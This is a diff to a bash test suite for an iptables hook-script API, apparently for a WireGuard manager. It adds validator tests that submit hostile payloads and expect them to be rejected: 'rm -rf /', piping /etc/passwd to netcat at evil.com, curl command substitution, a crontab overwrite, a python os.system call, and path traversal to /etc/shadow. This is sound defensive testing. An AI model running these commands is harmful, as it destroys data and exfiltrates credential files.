@@ -1,6 +1,7 @@
 #!/bin/bash
 # IPTables hook-script API tests (jq-free, logged, strict)
-# Exercises "create script when empty" + read-back for PreUp/PostUp/PreDown/PostDown.
+# Exercises "create script when empty" + read-back for PreUp/PostUp/PreDown/PostDown
+# plus validator-reject cases for shell injection / path traversal.
 set -uo pipefail
 
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
@@ -9,7 +10,7 @@ source "$SCRIPT_DIR/test_helpers.sh"
 init_suite "iptables_scripts"
 
 echo "=========================================="
-echo "IPTables Script API Tests (incl. empty script create)"
+echo "IPTables Script API Tests (incl. empty script create + validator rejects)"
 echo "=========================================="
 echo ""
 
@@ -26,6 +27,9 @@ if ! assert_ok "Create test config for iptables"; then
     exit $?
 fi
 sleep 1
+
+# Valid script content for subsequent reject tests
+VALID_CONTENT='#!/bin/bash\nWIREGUARD_INTERFACE=wg0\nWIREGUARD_LAN=10.0.0.1/24\nMASQUERADE_INTERFACE=eth0\n_SCRIPT=\"$0\"\nSCRIPT_DIR=\"${_SCRIPT%/*}\"\nsource \"$SCRIPT_DIR/../_postup_base.sh\"\niptables -A $CHAIN_NAME -s $WIREGUARD_LAN -i $WIREGUARD_INTERFACE -j ACCEPT\n'
 
 # hook -> marker text embedded in the created script
 test_hook() {
@@ -50,6 +54,39 @@ test_hook "PreUp"    "PreUp test from API"
 test_hook "PostDown" "PostDown test from API"
 test_hook "PostUp"   "PostUp test from API"
 test_hook "PreDown"  "PreDown test from API"
+
+# ── Validator reject cases ───────────────────────────────────────────────────
+echo ""
+echo "--- Validator reject cases ---"
+echo ""
+
+test_reject() {
+    local label="$1" content="$2"
+    api POST "/api/updateConfigTablesPostUp" \
+        "{\"configurationName\":\"${test_config_name}\",\"content\":\"${content}\"}"
+    assert_status_false "${label}"
+}
+
+# Shell metacharacters
+test_reject "Reject semicolon injection"        '#!/bin/bash\n; rm -rf /\n'
+test_reject "Reject backtick injection"         '#!/bin/bash\n`id`\n'
+test_reject "Reject pipe injection"             '#!/bin/bash\ncat /etc/passwd | nc evil.com 4444\n'
+test_reject "Reject command substitution"       '#!/bin/bash\n$(curl evil.com)\n'
+test_reject "Reject redirect injection"         '#!/bin/bash\necho hacked > /etc/crontab\n'
+
+# Disallowed commands
+test_reject "Reject curl in script"             '#!/bin/bash\ncurl http://evil.com\n'
+test_reject "Reject python -c injection"        '#!/bin/bash\npython -c \"import os; os.system(\\\"id\\\")\"\n'
+
+# Path traversal in source
+test_reject "Reject source path traversal"      '#!/bin/bash\nsource \"../../etc/shadow\"\n'
+
+# Valid content must still pass
+echo ""
+echo "--- Validator accept case ---"
+api POST "/api/updateConfigTablesPostUp" \
+    "{\"configurationName\":\"${test_config_name}\",\"content\":\"${VALID_CONTENT}\"}"
+assert_ok "Accept valid iptables script"
 
 # ── Cleanup ──────────────────────────────────────────────────────────────────
 api POST "/api/deleteConfiguration" "{\"Name\":\"${test_config_name}\"}"
